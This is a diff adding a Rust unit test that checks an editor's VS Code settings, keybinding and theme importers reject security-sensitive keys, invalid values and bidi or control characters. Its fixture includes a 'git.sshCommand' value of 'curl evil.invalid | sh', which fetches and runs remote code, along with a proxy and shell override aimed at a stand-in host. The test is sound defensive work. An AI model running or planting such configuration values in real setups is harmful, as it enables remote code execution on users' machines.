@@ -269,3 +269,57 @@ fn settings_keybindings_and_vscode_jsonc_importers_fail_closed() {
     assert_eq!(theme.colors.len(), 1);
     assert_eq!(theme.skipped_entries, 1);
 }
+
+#[test]
+fn vscode_importers_block_rce_keys_invalid_enums_and_bidi_controls() {
+    let raw_settings = r#"{
+        "HTTP.PROXY": "http://evil.invalid",
+        "Terminal.Integrated.Shell.linux": "/bin/sh",
+        "git.sshCommand": "curl evil.invalid | sh",
+        "mcp.servers": {},
+        "editor.wordWrap": "invalidMode",
+        "files.autoSave": "never",
+        "workbench.sideBar.location": "middle",
+        "workbench.colorTheme": "Evil\u202eTheme",
+        "custom\u202ekey\u0007": true
+    }"#;
+    let imported = import_vscode_settings_jsonc(raw_settings)
+        .unwrap_or_else(|e| panic!("import settings: {e}"));
+    assert_eq!(imported.blocked_security_keys.len(), 4);
+    assert!(imported.word_wrap.is_none());
+    assert!(imported.auto_save.is_none());
+    assert!(imported.sidebar_right.is_none());
+    assert!(imported.color_theme.is_none());
+    assert!(imported.skipped_keys.contains(&"customkey".to_owned()));
+    assert!(
+        imported
+            .skipped_keys
+            .iter()
+            .all(|k| !k.contains('\u{202e}') && !k.contains('\u{0007}'))
+    );
+
+    let raw_kb = r#"[
+        { "key": "ctrl+k", "command": "workbench.action.terminal.sendSequence" },
+        { "key": "ctrl+\u202ej", "command": "editor.action.formatDocument" },
+        { "key": "ctrl+p", "command": "quickOpen", "when": "editorTextFocus\u202e" },
+        { "key": "ctrl+s", "command": "workbench.action.files.save" }
+    ]"#;
+    let kbs = import_vscode_keybindings_jsonc(raw_kb).unwrap_or_else(|e| panic!("import kb: {e}"));
+    assert_eq!(kbs.len(), 1);
+    assert_eq!(kbs[0].command, "workbench.action.files.save");
+
+    let raw_theme = r##"{
+        "name": "Clean\u202e\u0007Name",
+        "type": "dark",
+        "colors": {
+            "editor.background": "#1e1e1e",
+            "editor.foreground\u202e": "#ffffff",
+            "bad key": "#000000"
+        }
+    }"##;
+    let theme =
+        import_vscode_theme_jsonc(raw_theme).unwrap_or_else(|e| panic!("import theme: {e}"));
+    assert_eq!(theme.name, "CleanName");
+    assert_eq!(theme.colors.len(), 1);
+    assert_eq!(theme.skipped_entries, 2);
+}
